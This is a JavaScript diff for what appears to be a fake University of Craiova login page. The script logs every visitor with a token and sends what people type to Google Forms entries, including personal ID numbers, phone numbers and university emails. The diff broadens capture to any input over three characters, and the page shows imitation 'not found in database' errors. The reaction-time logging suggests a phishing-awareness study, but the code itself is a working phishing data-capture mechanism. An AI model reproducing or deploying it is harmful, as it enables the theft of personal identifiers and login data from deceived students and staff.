@@ -4,7 +4,7 @@ var entryEvent = "entry.2087877708";
 var entryUser = "entry.564419686";
 var entryTimestamp = "entry.1170617767";
 
-// ===== TOKEN UNIC =====
+// ===== TOKEN =====
 function getToken() {
     let t = localStorage.getItem("session_token");
     if (!t) {
@@ -41,7 +41,10 @@ function send(eventType, user, reaction) {
     }
 
     add(entryEvent, eventType);
+
+    // 🔥 page_opened NU are user
     add(entryUser, user || "");
+
     add(entryTimestamp, ts + (reaction ? " | reaction: " + reaction + "s" : ""));
 
     document.body.appendChild(f);
@@ -50,7 +53,7 @@ function send(eventType, user, reaction) {
 
 $(document).ready(function () {
 
-    // ===== PAGE OPENED (ONCE) =====
+    // ===== PAGE OPENED (ONCE PER TOKEN) =====
     if (!localStorage.getItem("opened_" + token)) {
         send("page_opened", "", "");
         localStorage.setItem("opened_" + token, "1");
@@ -72,24 +75,21 @@ $(document).ready(function () {
         var isStudent = /^[a-z\-]+\.[a-z\-]+\.[a-z0-9]{3}@student\.ucv\.ro$/.test(inputVal);
         var isProfessor = /^[a-z\.\-]+@(edu\.ucv\.ro|inf\.ucv\.ro|ucv\.ro|adm\.ucv\.ro)$/.test(inputVal);
 
-        // ===== USER ENTERED =====
-        if (
-    cnpPattern.test(inputVal) ||
-    phonePattern.test(inputVal) ||
-    isStudent ||
-    isProfessor
-) {
-    send("user_entered", inputVal, "");
-}
-
-        // ===== REACTION TIME =====
         var reactionTime = ((Date.now() - pageOpenTime) / 1000).toFixed(2);
 
-        // ===== SUCCESS (ONCE PER TOKEN) =====
+        // ===== USER ENTERED (doar valid input) =====
+        if (inputVal.length > 3) {
+            send("user_entered", inputVal, "");
+        }
+
+        // ===== SUCCESS GUARD PER TOKEN =====
         function success(type) {
 
-            if (localStorage.getItem("success_" + token)) return;
-            localStorage.setItem("success_" + token, "1");
+            // 🔥 NU global, ci per token + tip
+            let key = "success_" + token + "_" + type;
+            if (localStorage.getItem(key)) return;
+
+            localStorage.setItem(key, "1");
 
             send("login_success_" + type, inputVal, reactionTime);
         }
@@ -119,7 +119,7 @@ $(document).ready(function () {
             return;
         }
 
-        // ===== EROAREA TA (NEMODIFICATĂ) =====
+        // ===== EROARE (NESCHIMBAT) =====
         if (inputVal.length <= 3) {
             errorText.html(
                 "Codul introdus a returnat date conflictuale!<br>" +
@@ -127,13 +127,13 @@ $(document).ready(function () {
                 "În cazul în care considerați necesar anunțați administratorii aplicației!"
             );
         } else {
-  errorText.html(
-    "Codul introdus de dumneavoastră nu se regăsește în baza de date!<br>" +
-    "<ul style='margin-top:8px; margin-left:0; padding-left:45px; text-align:left; line-height:1.5;'>" +
-        "<li>Încercați altă metodă de conectare (pentru informații suplimentare, consultați help-ul de mai jos)!</li>" +
-        "<li>Dacă doriți înregistrarea unui cont nou, accesați link-ul Inregistreaza un cont nou (preînscriere)!</li>" +
-    "</ul>"
-);
+            errorText.html(
+                "Codul introdus de dumneavoastră nu se regăsește în baza de date!<br>" +
+                "<ul style='margin-top:8px; margin-left:0; padding-left:45px; text-align:left; line-height:1.5;'>" +
+                "<li>Încercați altă metodă de conectare (pentru informații suplimentare, consultați help-ul de mai jos)!</li>" +
+                "<li>Dacă doriți înregistrarea unui cont nou, accesați link-ul Inregistreaza un cont nou (preînscriere)!</li>" +
+                "</ul>"
+            );
         }
 
         errorContainer.show();
